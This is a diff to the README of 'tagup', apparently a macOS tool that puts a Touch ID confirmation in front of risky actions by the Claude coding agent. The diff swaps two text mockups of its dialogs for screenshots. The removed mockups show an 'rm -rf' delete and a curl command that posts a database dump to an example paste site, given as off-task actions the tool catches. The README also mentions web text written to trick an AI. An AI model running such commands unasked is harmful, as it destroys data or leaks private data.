@@ -23,21 +23,12 @@ In baseball you **tag up**: touch the base before you advance. `tagup` makes Cla
 
 It also catches the **quiet changes** that are easy to miss in a long session: reading secrets, editing files outside the project, changing your shell startup or Claude's own settings, sending data off your Mac, and actions that don't match what you asked for.
 
-```
-┌─────────────────────────────────────────────────┐
-│  [tagup icon]                                   │
-│  tagup is trying to confirm Claude can          │
-│  delete files                                   │
-│                                                 │
-│  🔴 destructive command · asks every time       │
-│                                                 │
-│  $ rm -rf build/ dist/                          │
-│  🔢 deletes 412 files (38 MB)                   │
-│  💬 Claude: “Clean the old build output”        │
-│                                                 │
-│  Touch ID to allow this.            [ Cancel ]  │
-└─────────────────────────────────────────────────┘
-```
+<p align="center">
+  <picture>
+    <source media="(prefers-color-scheme: dark)" srcset="docs/screenshots/dialog-delete-dark.png">
+    <img src="docs/screenshots/dialog-delete-light.png" alt="The tagup Touch ID dialog asking to confirm Claude can delete files: the rm -rf command, 412 files (38 MB) to be deleted, and Claude's own description" width="444">
+  </picture>
+</p>
 
 The real command is always shown. The 💬 line is Claude's own description, so read it as Claude's claim. The 🔢 line is tagup's own count of what's about to change: files and bytes for a delete, uncommitted files for a `reset --hard`, rows for a `DELETE` with no `WHERE`, recipients for a message, commits for a push.
 
@@ -187,17 +178,12 @@ Fixed rules are predictable, but they miss things: a "Confirm" button on a page 
 
 It also checks **intent**: it reads your latest request to Claude and flags an action that doesn't match it.
 
-```
-tagup is trying to confirm Claude can
-upload a database dump to a paste site
-
-🔴 not what you asked · asks every time
-
-$ curl -X POST https://paste.example.com -d @dump.sql
-🎯 You asked: “fix the failing migration test”
-
-🤖 Sends the whole database dump to a public paste site
-```
+<p align="center">
+  <picture>
+    <source media="(prefers-color-scheme: dark)" srcset="docs/screenshots/dialog-offtask-dark.png">
+    <img src="docs/screenshots/dialog-offtask-light.png" alt="The tagup Touch ID dialog stopping an upload of a database dump to a paste site because it doesn't match what the user asked for" width="444">
+  </picture>
+</p>
 
 **It can only make tagup stricter.** The AI can add a stop. It can't remove one, shorten one or approve anything. Web pages can contain text written to trick an AI, so this matters: if a page convinces the model "this is harmless", the rules still apply exactly as before. If the model is slow (over 4 s by default), unreachable or has no key, tagup falls back to the rules alone.
 
